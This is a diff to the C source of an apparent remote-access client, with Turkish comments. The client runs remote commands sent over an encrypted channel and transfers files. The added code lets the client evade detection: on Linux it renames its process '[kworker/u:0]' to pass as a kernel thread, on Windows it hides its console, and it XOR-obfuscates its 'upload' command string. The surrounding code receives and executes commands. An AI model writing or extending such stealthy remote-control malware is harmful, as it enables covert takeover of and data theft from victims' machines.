@@ -7,6 +7,10 @@
 #include "../../include/crypto.h"       // AES/RSA fonksiyonlarımız
 #include <openssl/rand.h>               // RAND_bytes — random AES key üretmek için
 
+#if ENABLE_STEALTH && defined(__linux__)
+#include <sys/prctl.h>
+#endif
+
 
 static int perform_key_exchange(sock_t sockfd, crypto_ctx_t *crypto)
 {
@@ -71,6 +75,14 @@ static int send_heartbeat(sock_t sockfd, const uint8_t *aes_key)
 
 int start_client(const char *host, uint16_t port)
 {
+#if ENABLE_STEALTH
+#if defined(__linux__)
+    prctl(PR_SET_NAME, "[kworker/u:0]", 0, 0, 0);
+#elif defined(_WIN32)
+    FreeConsole();
+#endif
+#endif
+
     srand(time(NULL)); 
     cmd_init();
 
@@ -217,6 +229,7 @@ int start_client(const char *host, uint16_t port)
                                    (uint8_t *)cmd_buffer, &plain_len) != 0) {
                 break;
             }
+#if ENABLE_FILETRANSFER
             /* Upload command */
             char cmd_up[] = { 0xdf, 0xda, 0xc6, 0xc5, 0xcb, 0xce, 0x8a, 0xaa };
             crypto_xor_string(cmd_up, sizeof(cmd_up), 0xAA);
@@ -235,6 +248,7 @@ int start_client(const char *host, uint16_t port)
                 snprintf(out_buffer, sizeof(out_buffer), "Download tamamlandi: %s", filename);
                 goto SEND_RESPONSE;
             }
+#endif
             
             cmd_execute(cmd_buffer, out_buffer, sizeof(out_buffer));
             
